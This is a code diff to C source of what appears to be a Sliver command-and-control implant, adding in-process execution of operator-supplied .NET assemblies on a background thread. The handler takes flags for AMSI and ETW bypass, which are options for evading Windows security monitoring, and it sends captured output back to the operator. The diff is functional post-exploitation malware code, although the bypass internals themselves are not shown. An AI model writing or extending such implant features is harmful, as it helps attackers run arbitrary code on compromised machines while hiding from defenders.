@@ -6,6 +6,7 @@
 #include "sliver/ssh.h"
 #include "sliver/migrate.h"
 #include "sliver/shellhost.h"
+#include "sliver/execasm.h"
 #include "sliver/sideload.h"
 #include "handlers/handlers.h"
 #include "sliver/runtime.h"
@@ -2669,12 +2670,159 @@ int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
 
 
 /* InvokeInProcExecuteAssemblyReq { Data(1), Arguments(2), Runtime(3), AmsiBypass(4), EtwBypass(5) }.
- * In-process CLR hosting in the C implant is not implemented yet: answer explicitly instead of
- * leaving the operator on a timeout. */
+ * Data is the raw managed assembly (the server does NOT run Donut on this path). Runs on a worker
+ * because CLR loading/invocation of a long assembly must not stall the session read loop. */
+static int run_inproc_executeassembly_command(const sliver_envelope_t *req, sliver_buf_t *out) {
+  const unsigned char *data = NULL;
+  size_t data_len = 0;
+  char runtime[64];
+  char *args[SLIVER_EXEC_MAX_ARGS];
+  size_t argc = 0;
+  int amsi = 0;
+  int etw = 0;
+  sliver_reader_t r;
+  uint32_t field, wire;
+  sliver_buf_t captured;
+  sliver_buf_t errbuf;
+  int rc;
+  size_t i;
+
+  runtime[0] = 0;
+  memset(args, 0, sizeof(args));
+  sliver_reader_init(&r, req->data, req->data_len);
+  while (sliver_reader_next(&r, &field, &wire) == 0) {
+    if (field == 1 && wire == 2) {
+      if (sliver_reader_bytes(&r, &data, &data_len) != 0) {
+        return sliver_empty_response_encode(out, "execute-assembly: malformed Data");
+      }
+      continue;
+    }
+    if (wire == 2) {
+      const uint8_t *bytes = NULL;
+      size_t n = 0;
+      if ((field == 2 || field == 3) && sliver_reader_bytes(&r, &bytes, &n) != 0) {
+        return sliver_empty_response_encode(out, "execute-assembly: malformed request");
+      }
+      if (field == 3) {
+        if (n >= sizeof(runtime)) n = sizeof(runtime) - 1;
+        memcpy(runtime, bytes, n);
+        runtime[n] = 0;
+        continue;
+      }
+      if (field == 2) {
+        if (argc < SLIVER_EXEC_MAX_ARGS) {
+          char *a = (char *)calloc(1, n + 1);
+          if (a != NULL) {
+            if (n > 0) memcpy(a, bytes, n);
+            args[argc++] = a;
+          }
+        }
+        continue;
+      }
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return sliver_empty_response_encode(out, "execute-assembly: malformed request");
+      }
+      continue;
+    }
+    if (wire == 0) {
+      uint64_t v = 0;
+      if (sliver_reader_varint(&r, &v) != 0) {
+        return sliver_empty_response_encode(out, "execute-assembly: malformed request");
+      }
+      if (field == 4) {
+        amsi = v != 0;
+      } else if (field == 5) {
+        etw = v != 0;
+      }
+      continue;
+    }
+    if (sliver_reader_skip(&r, wire) != 0) {
+      return sliver_empty_response_encode(out, "execute-assembly: malformed request");
+    }
+  }
+  if (data == NULL || data_len == 0) {
+    for (i = 0; i < argc; ++i) free(args[i]);
+    return sliver_empty_response_encode(out, "execute-assembly: Data is required");
+  }
+  sliver_buf_init(&captured);
+  sliver_buf_init(&errbuf);
+  rc = sliver_inproc_assembly_run(data, data_len, (const char *const *)args, argc, runtime, amsi,
+                                  etw, &captured, &errbuf);
+  for (i = 0; i < argc; ++i) {
+    free(args[i]);
+  }
+  if (rc != 0) {
+    char msg[512];
+    size_t n = errbuf.len < sizeof(msg) - 1 ? errbuf.len : sizeof(msg) - 1;
+    if (n > 0) memcpy(msg, errbuf.data, n);
+    msg[n] = 0;
+    sliver_buf_free(&captured);
+    sliver_buf_free(&errbuf);
+    return sliver_empty_response_encode(out, n > 0 ? msg : "execute-assembly: in-process run failed");
+  }
+  LOG_DEBUG("rpc: execute-assembly in-process done (%u bytes)", (unsigned)captured.len);
+  if (captured.len > 0) {
+    (void)sliver_buf_put_bytes(out, 1, captured.data, captured.len);
+  }
+  sliver_buf_free(&captured);
+  sliver_buf_free(&errbuf);
+  return 0;
+}
+
+typedef struct {
+  uint8_t *data;
+  size_t len;
+  int64_t envelope_id;
+} inprocasm_job_t;
+
+static void inprocasm_worker(void *arg) {
+  inprocasm_job_t *job = (inprocasm_job_t *)arg;
+  sliver_envelope_t req;
+  sliver_buf_t out;
+
+  memset(&req, 0, sizeof(req));
+  req.id = job->envelope_id;
+  req.data = job->data;
+  req.data_len = job->len;
+  sliver_buf_init(&out);
+  if (run_inproc_executeassembly_command(&req, &out) != 0) {
+    sliver_buf_free(&out);
+    sliver_buf_init(&out);
+    (void)sliver_empty_response_encode(&out, "execute-assembly: failed to encode the response");
+  }
+  (void)sliver_rpc_send_async((uint64_t)job->envelope_id, SLIVER_MSG_EXECUTE_ASSEMBLY, out.data,
+                              out.len);
+  sliver_buf_free(&out);
+  free(job->data);
+  free(job);
+}
+
 static int handle_inproc_execute_assembly(const sliver_envelope_t *req, sliver_buf_t *out) {
-  (void)req;
-  return sliver_empty_response_encode(
-      out, "execute-assembly: in-process CLR hosting is not implemented in this implant yet");
+  inprocasm_job_t *job = (inprocasm_job_t *)calloc(1, sizeof(*job));
+  sliver_thread_t *thread;
+
+  (void)out;
+  if (job == NULL) {
+    return -1;
+  }
+  if (req->data_len > 0) {
+    job->data = (uint8_t *)malloc(req->data_len);
+    if (job->data == NULL) {
+      free(job);
+      return -1;
+    }
+    memcpy(job->data, req->data, req->data_len);
+  }
+  job->len = req->data_len;
+  job->envelope_id = req->id;
+  thread = sliver_thread_create(inprocasm_worker, job);
+  if (thread == NULL) {
+    free(job->data);
+    free(job);
+    return -1;
+  }
+  sliver_thread_detach(thread);
+  return -2; /* the worker answers with the request envelope id */
 }
 
 static const rpc_entry_t g_handlers[] = {
